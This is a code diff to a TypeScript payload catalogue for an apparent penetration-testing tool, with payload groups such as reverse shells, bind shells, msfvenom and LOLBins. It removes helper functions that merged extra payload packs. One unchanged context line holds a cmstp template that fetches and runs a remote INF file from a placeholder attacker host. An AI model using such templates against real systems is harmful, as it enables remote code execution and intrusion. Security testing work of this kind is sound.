@@ -1,5 +1,3 @@
-import { PayloadEntry } from "../../lib/api"
-
 export type Platform = "linux" | "windows" | "any"
 export type Group = "reverse" | "bind" | "listener" | "msfvenom" | "tty" | "web" | "transfer" | "lolbin"
 
@@ -450,18 +448,3 @@ export const PAYLOADS: Payload[] = [
     template: "cmstp /ni /s http://{{lhost}}:{{lport}}/FILE.inf",
   },
 ]
-
-const VALID_PLATFORMS = ["linux", "windows", "any"] as const
-
-export function packToPayload(e: PayloadEntry): Payload | null {
-  const group = GROUPS.find((g) => g.id === e.group)?.id
-  if (!group) return null
-  const platform = VALID_PLATFORMS.find((p) => p === e.platform) ?? "any"
-  return { id: e.id, group, label: e.label, platform, template: e.template, encodable: e.encodable }
-}
-
-export function mergePayloadPacks(entries: PayloadEntry[]): Payload[] {
-  const extra = entries.map(packToPayload).filter((p): p is Payload => p !== null)
-  const extraIds = new Set(extra.map((p) => p.id))
-  return [...PAYLOADS.filter((p) => !extraIds.has(p.id)), ...extra]
-}
